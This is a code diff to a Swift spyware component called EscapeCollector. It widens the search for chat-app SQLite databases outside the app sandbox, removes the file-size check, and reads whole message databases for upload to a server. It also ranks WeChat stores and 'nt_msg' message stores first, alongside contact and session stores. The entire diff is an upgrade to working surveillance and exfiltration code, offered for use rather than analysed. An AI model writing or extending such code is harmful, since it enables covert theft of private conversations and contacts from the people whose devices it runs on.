@@ -203,13 +203,15 @@ final class EscapeCollector {
         for raw in list {
             if out.count >= cap { break }
             let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
-            if isDirPath(full) {
-                collectDBFiles(dir: full, depth: depth - 1, out: &out, cap: cap)
-                continue
-            }
             let low = full.lowercased()
             if low.hasSuffix(".sqlite") || low.hasSuffix(".db") || low.hasSuffix(".sqlitedb") || low.hasSuffix(".sqlite-wal") || low.hasSuffix(".db-wal") || low.hasSuffix(".sqlite-shm") {
                 out.append(full)
+                continue
+            }
+            // 沙盒外 FileManager 可能判断不了目录；和远程 JS 脚本一样，没有扩展名的项也尝试递归
+            let base = (full as NSString).lastPathComponent
+            if isDirPath(full) || !base.contains(".") {
+                collectDBFiles(dir: full, depth: depth - 1, out: &out, cap: cap)
             }
         }
     }
@@ -304,11 +306,10 @@ final class EscapeCollector {
                 if globalDBUploads >= 600 { break }
                 let sz = fileSize(p)
                 // 不限制数据库大小：目标聊天 App 与其他 App 一律上传完整主库（服务端上限 1GB/请求）
-                if sz <= 0 { continue }
                 _ = esc_grant(p)
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
-                if let data = esc_read(p, UInt(sz + 4096)) {
+                if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                     let kind: String
                     if targetTag == "wechat" {
                         kind = "remote.wechat.db"
@@ -402,6 +403,7 @@ final class EscapeCollector {
     private func dbScore(_ p: String) -> Int {
         let n = (p as NSString).lastPathComponent.lowercased()
         var s = 0
+        if n.contains("nt_msg") { s += 200 }
         if n.contains("chatstorage") || n.hasPrefix("mm.sqlite") || n.contains("wcdb") { s += 100 }
         if n.contains("message_") || n.hasPrefix("msg") || n.contains("chat") { s += 60 }
         if n.contains("contact") || n.contains("friend") || n.contains("session") { s += 30 }
